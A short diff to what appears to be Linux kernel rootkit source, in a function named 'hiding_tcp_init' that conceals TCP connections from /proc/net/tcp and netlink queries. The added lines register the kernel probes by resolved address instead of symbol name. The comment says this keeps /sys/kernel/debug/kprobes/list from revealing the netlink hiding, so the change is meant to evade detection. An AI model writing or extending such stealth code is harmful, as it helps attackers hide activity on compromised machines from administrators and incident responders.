@@ -1014,7 +1014,22 @@ notrace int hiding_tcp_init(void)
      * fine — the rest of the toolkit must still come up. */
     fh_install_hooks_optional(hooks, ARRAY_SIZE(hooks));
 
-    /* Non-fatal: /proc/net/tcp hiding still works if these fail. */
+    /* Non-fatal: /proc/net/tcp hiding still works if these fail.
+     * Register by resolved address (not symbol_name): /sys/kernel/debug/
+     * kprobes/list would otherwise print the symbol names and expose the
+     * netlink hiding. */
+    {
+        unsigned long a = (unsigned long)resolve_sym("netlink_dump");
+        if (a) {
+            nch_nl_dump_rp.kp.symbol_name = NULL;
+            nch_nl_dump_rp.kp.addr = (kprobe_opcode_t *)a;
+        }
+        a = (unsigned long)resolve_sym("netlink_unicast");
+        if (a) {
+            nch_nl_uni_kp.symbol_name = NULL;
+            nch_nl_uni_kp.addr = (kprobe_opcode_t *)a;
+        }
+    }
     if (register_kretprobe(&nch_nl_dump_rp) == 0)
         nch_nl_dump_rp_on = true;
     if (register_kprobe(&nch_nl_uni_kp) == 0)
